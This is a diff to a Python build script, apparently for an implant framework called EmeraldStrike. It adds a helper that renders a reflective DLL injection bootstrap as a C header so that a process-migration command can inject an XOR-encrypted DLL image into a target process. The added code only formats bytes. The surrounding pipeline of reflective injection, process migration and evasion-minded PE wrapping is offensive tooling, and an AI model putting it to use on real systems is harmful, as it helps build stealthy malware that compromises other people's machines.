@@ -373,6 +373,36 @@ def assemble_rdi(bootstrap: bytes, dll: bytes) -> bytes:
     return bootstrap + descriptor + encrypted
 
 
+# ── Embedded bootstrap header (W3/migrate) ──────────────────────────────────
+def render_bootstrap_header(bootstrap: bytes) -> str:
+    """Render the RDI bootstrap as an include/es_bootstrap.h-shaped string.
+
+    Emits the bootstrap bytes as a C array plus an ES_BOOTSTRAP_SIZE define,
+    so W3 (cmd_migrate) can embed the stage-0 blob in the DLL image and
+    re-compose [bootstrap][descriptor][XOR image] for a target process.
+    """
+    if not bootstrap:
+        raise ValueError("empty RDI bootstrap")
+    lines = [
+        "#ifndef EMERALDSTRIKE_ES_BOOTSTRAP_H",
+        "#define EMERALDSTRIKE_ES_BOOTSTRAP_H",
+        "",
+        f"#define ES_BOOTSTRAP_SIZE {len(bootstrap)}",
+        "",
+        "// RDI stage-0 bootstrap (rendered by build/esbuild.py; P2 W1)",
+        "static const unsigned char ES_BOOTSTRAP_BYTES[ES_BOOTSTRAP_SIZE] = {",
+    ]
+    for i in range(0, len(bootstrap), 16):
+        chunk = ", ".join(f"0x{b:02x}" for b in bootstrap[i:i + 16])
+        lines.append(f"    {chunk},")
+    lines += [
+        "};",
+        "",
+        "#endif // EMERALDSTRIKE_ES_BOOTSTRAP_H",
+    ]
+    return "\n".join(lines) + "\n"
+
+
 # ── Zero-RWX PE wrapper source ─────────────────────────────────────────────
 def _djb2(s: bytes, key: int = 5381) -> int:
     h = key
